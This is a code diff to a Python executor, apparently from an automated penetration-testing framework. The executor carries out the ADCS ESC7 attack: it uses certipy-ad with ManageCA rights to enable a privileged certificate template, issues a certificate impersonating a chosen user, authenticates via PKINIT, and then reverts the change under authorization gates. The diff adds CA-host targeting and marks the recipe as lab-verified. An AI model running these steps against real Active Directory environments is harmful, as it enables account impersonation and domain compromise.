@@ -4,7 +4,8 @@ The executor reads the CA's template list before publishing a previously absent
 template, then requests a directly issued SAN certificate. It disables only
 the template it added and verifies absence with a second CA template listing.
 Pending-request approval and officer self-assignment are separate ESC7 paths
-and are not implemented here. This recipe has not been GOAD-proven.
+and are not implemented here. The publication path was proved in a reversible
+GOAD fixture on 2026-11-29.
 """
 from __future__ import annotations
 
@@ -46,10 +47,11 @@ class ADCSESC7Executor(ADCSRequestExecutor):
     """ESC7: CA ACL ManageCA/ManageCertificates -> enable CA template -> enroll -> REVERT."""
 
     technique = "ADCS-ESC7"
+    verified_recipe = True
     template_default = "SubCA"
     template_description = ("The (high-privilege) certificate template to enable on the "
                             "CA via ManageCA, then request a cert on.")
-    recipe_ref = ("UNVERIFIED ADCS-ESC7 ManageCA direct-issue path: certipy-ad ca "
+    recipe_ref = ("GOAD-fixture-verified ADCS-ESC7 ManageCA direct-issue path: certipy-ad ca "
                   "-list-templates (baseline) ; -enable-template <T> ; certipy-ad req "
                   "-template <T> -upn <impersonate> -> auth (PKINIT) -> nxc smb --use-kcache ; "
                   "ROLLBACK -disable-template <T> + independent -list-templates "
@@ -60,9 +62,11 @@ class ADCSESC7Executor(ADCSRequestExecutor):
         dc = ctx.config.dc_ip
         scheme = f" -ldap-scheme {v['ldap_scheme']}" if v.get("ldap_scheme") else ""
         return [
-            f"certipy-ad ca -ca {v['ca']} -list-templates   (confirm template absent)",
+            f"certipy-ad ca -ca {v['ca']} -target {v['ca_host']} "
+            "-list-templates   (confirm template absent)",
             f"certipy-ad ca -u <op>@{ctx.config.domain} -p *** -dc-ip {dc} -ca {v['ca']} "
-            f"-enable-template {v['template']}   (ManageCA write: enable the template)",
+            f"-target {v['ca_host']} -enable-template {v['template']} "
+            "(ManageCA write: enable the template)",
             f"certipy-ad req -u <op>@{ctx.config.domain} -p *** -dc-ip {dc} -ca {v['ca']} "
             f"-template {v['template']} -upn {v['impersonate']}@{ctx.config.domain} "
             f"-target {v['ca_host']}{scheme}   (issue cert -> pfx + serial)",
@@ -114,6 +118,7 @@ class ADCSESC7Executor(ADCSRequestExecutor):
             gate["op"] = "adcs_ca_manage_write"
 
         list_argv = ["certipy-ad", "ca", *op_auth, "-dc-ip", dc, "-ca", ca,
+                     "-target", ca_host,
                      "-list-templates"]
         baseline_res = ctx.runner.run(list_argv, timeout=cfg.tool_timeout_s)
         baseline = _enabled_templates(
@@ -125,13 +130,14 @@ class ADCSESC7Executor(ADCSRequestExecutor):
             errors.append("ca_template_already_enabled")
             return finish_artifact(steps, gate, mutation, None, False, errors)
         enable_argv = ["certipy-ad", "ca", *op_auth, "-dc-ip", dc, "-ca", ca,
+                      "-target", ca_host,
                       "-enable-template", template]
         # Register BEFORE the write: the CA-revert obligation AND the
         # key-material snapshot (a cert is issued next) share ONE obligation dict,
         # mirroring ESC4/ESC1's own single pending-teardown-updated-in-place pattern.
         ctx._pending_teardown = {
             **key_material_obligation(out_dir, ca=ca, serial=None),
-            "template": template,
+            "template": template, "ca_host": ca_host,
         }
         res = ctx.runner.run(enable_argv, timeout=cfg.tool_timeout_s, cwd=str(out_dir))
         enable_out = (res.stdout or "") + (res.stderr or "")
@@ -208,7 +214,7 @@ class ADCSESC7Executor(ADCSRequestExecutor):
 
         # 5) rollback: revert the CA's enabled-template setting (verified) + destroy
         #    key material.
-        self._rollback(ctx, ca, template, mutation, steps, errors, pfx, ccache)
+        self._rollback(ctx, ca, ca_host, template, mutation, steps, errors, pfx, ccache)
         if mutation["applied"]:
             errors.append(f"advisory:rotate_credentials:{impersonate}@{cfg.domain}")
             if serial:
@@ -223,14 +229,16 @@ class ADCSESC7Executor(ADCSRequestExecutor):
                              "template": obligation.get("template")}) == "denied":
             return {"performed": False, "verified": False, "method": None}
         revert_ok, absent_confirmed = self._revert_ca_template(
-            ctx, obligation.get("ca"), obligation.get("template"))
+            ctx, obligation.get("ca"), obligation.get("ca_host"),
+            obligation.get("template"))
         key_ok = self._destroy_key_material(key_material_paths(obligation), [])
         return {"performed": True,
                "verified": bool(revert_ok and absent_confirmed and key_ok),
                "method": "revert CA enabled-template setting (verified read-back) "
                          "+ destroy issued-cert key material"}
 
-    def _rollback(self, ctx, ca, template, mutation, steps, errors, pfx, ccache) -> None:
+    def _rollback(self, ctx, ca, ca_host, template, mutation, steps, errors,
+                  pfx, ccache) -> None:
         if not mutation["applied"]:
             return
         if ctx.authorizer.authorize(
@@ -240,7 +248,8 @@ class ADCSESC7Executor(ADCSRequestExecutor):
         mutation["rollback"]["performed"] = True
         mutation["rollback"]["method"] = ("revert CA enabled-template setting (verified "
                                           "read-back) + destroy issued-cert key material")
-        revert_ok, absent_confirmed = self._revert_ca_template(ctx, ca, template, steps=steps)
+        revert_ok, absent_confirmed = self._revert_ca_template(
+            ctx, ca, ca_host, template, steps=steps)
         paths = [p for p in (pfx, ccache) if p]
         if ctx._pending_teardown is not None:
             paths.extend(key_material_paths(ctx._pending_teardown))
@@ -249,7 +258,7 @@ class ADCSESC7Executor(ADCSRequestExecutor):
         if not mutation["rollback"]["verified"]:
             errors.append("rollback_unverified")
 
-    def _revert_ca_template(self, ctx, ca, template, steps=None):
+    def _revert_ca_template(self, ctx, ca, ca_host, template, steps=None):
         """Disable the template on the CA, THEN a POSITIVE, independent read-back
         (``certipy-ad find -vulnerable``) confirming the ESC7 marker for this CA
         is ABSENT -- never trust the disable call's own exit code."""
@@ -257,6 +266,7 @@ class ADCSESC7Executor(ADCSRequestExecutor):
         cfg = ctx.config
         op_auth = self._op_auth_argv(cfg)
         disable_argv = ["certipy-ad", "ca", *op_auth, "-dc-ip", cfg.dc_ip, "-ca", ca,
+                        "-target", ca_host,
                         "-disable-template", template]
         res = ctx.runner.run(disable_argv, timeout=cfg.tool_timeout_s)
         disable_out = (res.stdout or "") + (res.stderr or "")
@@ -266,7 +276,7 @@ class ADCSESC7Executor(ADCSRequestExecutor):
                                 returncode=res.returncode,
                                 note="ca setting reverted" if revert_ok else "revert failed"))
         list_argv = ["certipy-ad", "ca", *op_auth, "-dc-ip", cfg.dc_ip,
-                     "-ca", ca, "-list-templates"]
+                     "-ca", ca, "-target", ca_host, "-list-templates"]
         res = ctx.runner.run(list_argv, timeout=cfg.tool_timeout_s)
         enabled = _enabled_templates(res, (res.stdout or "") + (res.stderr or ""))
         absent_confirmed = enabled is not None and template not in enabled
